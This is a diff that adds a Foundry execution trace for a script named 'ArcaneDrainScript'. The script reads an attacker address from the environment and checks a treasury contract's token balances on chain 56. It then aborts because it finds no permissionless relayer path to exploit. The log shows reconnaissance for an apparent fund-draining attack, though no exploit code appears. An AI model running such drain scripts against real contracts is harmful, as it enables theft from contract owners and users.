@@ -1,0 +1,25 @@
+No files changed, compilation skipped
+Traces:
+  [1231890] → new ArcaneDrainScript@0x9f7cF1d1F558E57ef88a59ac3D47214eF25B6A06
+    └─ ← [Return] 6153 bytes of code
+
+  [41040] ArcaneDrainScript::run()
+    ├─ [0] VM::envOr("EXPECTED_CHAIN_ID", 0) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envAddress("ATTACKER") [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [2531] 0x55d398326f99059fF775485246999027B3197955::balanceOf(0xCf3eFCF158Da8017549C963541ba43C08cbe3163) [staticcall]
+    │   └─ ← [Return] 15181099558740659721 [1.518e19]
+    ├─ [9796] 0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d::balanceOf(0xCf3eFCF158Da8017549C963541ba43C08cbe3163) [staticcall]
+    │   ├─ [2553] 0xBA5Fe23f8a3a24BEd3236F05F2FcF35fd0BF0B5C::balanceOf(0xCf3eFCF158Da8017549C963541ba43C08cbe3163) [delegatecall]
+    │   │   └─ ← [Return] 9390448237949343945 [9.39e18]
+    │   └─ ← [Return] 9390448237949343945 [9.39e18]
+    ├─ [2534] 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c::balanceOf(0xCf3eFCF158Da8017549C963541ba43C08cbe3163) [staticcall]
+    │   └─ ← [Return] 279635118368440 [2.796e14]
+    ├─ [0] VM::envOr("CALLDATA_HEX", "") [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ emit Preflight(chainId: 56, attacker: 0x1111111111111111111111111111111111111111, treasury: 0xCf3eFCF158Da8017549C963541ba43C08cbe3163, nativeBalance: 303101701766392237 [3.031e17], stableOrWrappedA: 15181099558740659721 [1.518e19], stableOrWrappedB: 9390727873067712385 [9.39e18], token0x0Balance: 0, token0x0CodeSize: 0, relayerActive: false, calldataBytes: 964)
+    └─ ← [Revert] ABORT: BSC_TOKEN_NO_CODE - 0x0 token 0x5a3e... has no code; registerRelayer reverts at balanceOf, no permissionless relayer path
+
+
+Error: script failed: ABORT: BSC_TOKEN_NO_CODE - 0x0 token 0x5a3e... has no code; registerRelayer reverts at balanceOf, no permissionless relayer path
